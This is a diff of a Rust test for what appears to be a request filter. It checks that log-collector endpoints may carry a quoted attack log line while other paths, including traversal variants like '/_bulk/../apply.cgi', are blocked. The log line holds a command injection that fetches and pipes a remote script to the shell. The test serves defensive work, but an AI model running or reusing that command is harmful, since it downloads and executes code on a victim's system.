@@ -488,3 +488,38 @@ fn random_receivers() {
     assert!(!hidden.iter().any(|h| h.1), "in prevent");
     assert!(hidden.len() as u64 <= 1 + cases / 1000);
 }
+
+/// Log lines quote the attacks that other servers saw.
+#[test]
+fn a_log_collector_may_store_attacks_as_text() {
+    let line =
+        r#"{"message":"198.51.100.4 - - \"GET /a?x=1;wget http://198.51.100.9/a.sh|sh HTTP/1.1\" 404"}"#;
+    let mut check = |page: &str, stopped: bool| {
+        let mut lab = Lab::new(true, false);
+        lab.open(None);
+        let size = line.len();
+        let q = format!("POST {page} HTTP/1.1\r\nHost: d\r\nContent-Length: {size}\r\n\r\n{line}");
+        lab.pieces(0, None, q.as_bytes(), 1400);
+        assert_eq!(lab.stopped > 0, stopped, "{page}");
+    };
+    for page in [
+        "/_bulk",
+        "/logs-1/_bulk?refresh=true",
+        "/loki/api/v1/push",
+        "/services/collector/event",
+        "/api/4/envelope/",
+    ] {
+        check(page, false);
+    }
+    for page in [
+        "/",
+        "/apply.cgi",
+        "/_bulk/../apply.cgi",
+        "/a/b/_bulk",
+        "/apply.cgi?/_bulk",
+        "/loki/api/v1/push/x",
+        "//_bulk",
+    ] {
+        check(page, true);
+    }
+}
